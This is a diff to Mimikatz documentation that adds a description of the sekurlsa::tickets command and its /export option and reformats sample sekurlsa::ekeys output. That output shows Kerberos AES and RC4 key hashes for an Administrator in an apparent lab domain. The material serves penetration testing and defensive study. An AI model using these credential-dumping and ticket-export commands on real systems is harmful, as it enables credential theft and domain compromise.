@@ -96,6 +96,11 @@ Program : cmd /k dir \\win81.chocolate.local\test\flag.txt
 * Golden Ticket: [kerberos::golden](module-~-kerberos#golden)
 
 ## tickets
+This command lists, and can export in files, `Kerberos` tickets.
+
+**Arguments:*
+* `/export` - _optional_ - tickets are exported in `.kirbi` files. They start with `LUID` and group number (`0` = `TGS`, `1` = `client ticket`(?) and `2` = `TGT`)
+
 ```
 mimikatz # sekurlsa::tickets /export
 
@@ -148,19 +153,22 @@ SID               : S-1-5-21-130452501-2365100805-3685010670-500
 ```
 mimikatz # sekurlsa::ekeys
 
-Authentication Id : 0 ; 249081 (00000000:0003ccf9)
-Session           : Interactive from 1
+Authentication Id : 0 ; 541043 (00000000:00084173)
+Session           : Interactive from 2
 User Name         : Administrateur
 Domain            : CHOCOLATE
 SID               : S-1-5-21-130452501-2365100805-3685010670-500
 
-        Key List @ 0107B968
-        aes256_hmac       : b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9
-        rc4_hmac_nt       : cc36cf7a8514893efccd332446158b1a
-        rc4_hmac_old      : cc36cf7a8514893efccd332446158b1a
-        rc4_md4           : cc36cf7a8514893efccd332446158b1a
-        rc4_hmac_nt_exp   : cc36cf7a8514893efccd332446158b1a
-        rc4_hmac_old_exp  : cc36cf7a8514893efccd332446158b1a
+         * Username : Administrateur
+         * Domain   : CHOCOLATE.LOCAL
+         * Password : (null)
+         * Key List :
+           aes256_hmac       b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9
+           rc4_hmac_nt       cc36cf7a8514893efccd332446158b1a
+           rc4_hmac_old      cc36cf7a8514893efccd332446158b1a
+           rc4_md4           cc36cf7a8514893efccd332446158b1a
+           rc4_hmac_nt_exp   cc36cf7a8514893efccd332446158b1a
+           rc4_hmac_old_exp  cc36cf7a8514893efccd332446158b1a
 ```
 
 ## dpapi
